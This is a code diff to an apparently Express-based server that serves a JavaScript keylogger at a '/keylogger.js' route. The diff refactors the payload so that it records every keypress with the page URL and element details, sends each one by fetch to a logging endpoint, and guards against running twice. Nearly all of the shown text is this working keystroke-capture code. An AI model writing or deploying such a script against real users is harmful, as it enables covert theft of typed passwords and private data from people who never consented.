@@ -89,34 +89,47 @@ app.delete('/logs', (req, res) => {
 app.get('/keylogger.js', (req, res) => {
   res.setHeader('Content-Type', 'application/javascript');
   res.send(`
-    // Simple keylogger script
-    (function() {
-      const logEndpoint = 'http://localhost:${PORT}/log';
-      
-      document.addEventListener('keydown', function(e) {
-        // Prepare the data to send
-        const data = {
-          key: e.key,
-          timestamp: Date.now(),
-          page: window.location.href,
-          metadata: {
-            target: e.target.tagName,
-            id: e.target.id || null,
-            class: e.target.className || null
-          }
-        };
+    // Prevent multiple keylogger instances
+    if (!window.keyloggerActive) {
+      // Simple keylogger script
+      (function() {
+        const logEndpoint = 'http://localhost:${PORT}/log';
         
-        // Send the keystroke to our server
-        fetch(logEndpoint, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify(data),
-          mode: 'cors'
-        }).catch(err => console.error('Failed to send keystroke', err));
-      });
-      
-      console.log('Keylogger activated');
-    })();
+        // Mark as active
+        window.keyloggerActive = true;
+        
+        function keyloggerHandler(e) {
+          // Prepare the data to send
+          const data = {
+            key: e.key,
+            timestamp: Date.now(),
+            page: window.location.href,
+            metadata: {
+              target: e.target.tagName,
+              id: e.target.id || null,
+              class: e.target.className || null
+            }
+          };
+          
+          // Send the keystroke to our server
+          fetch(logEndpoint, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(data),
+            mode: 'cors'
+          }).catch(err => console.error('Failed to send keystroke', err));
+        }
+        
+        // Store the handler globally so it can be removed
+        window.keyloggerHandler = keyloggerHandler;
+        
+        document.addEventListener('keydown', keyloggerHandler);
+        
+        console.log('Keylogger activated');
+      })();
+    } else {
+      console.log('Keylogger already active, skipping...');
+    }
   `);
 });
 
